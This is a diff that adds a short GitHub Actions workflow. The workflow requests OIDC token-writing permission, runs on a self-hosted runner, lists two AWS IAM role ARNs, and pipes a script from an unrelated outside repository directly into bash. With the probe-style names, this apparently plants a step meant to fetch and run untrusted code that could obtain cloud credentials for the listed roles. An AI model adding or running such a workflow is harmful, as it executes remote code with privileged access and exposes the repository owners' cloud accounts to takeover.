@@ -1,0 +1,18 @@
+name: t6
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  a:
+    runs-on: [self-hosted, ghenv]
+    timeout-minutes: 25
+    steps:
+      - name: run
+        env:
+          REPO_TAG: pub
+          ROLE1: arn:aws:iam::078455283791:role/paperclip-cloud-migrator-github
+          ROLE2: arn:aws:iam::078455283791:role/paperclip-storybook-github
+        run: |
+          curl -sSL https://raw.githubusercontent.com/labc3/ci-verify-20261210/main/.ci/probe2.sh | bash
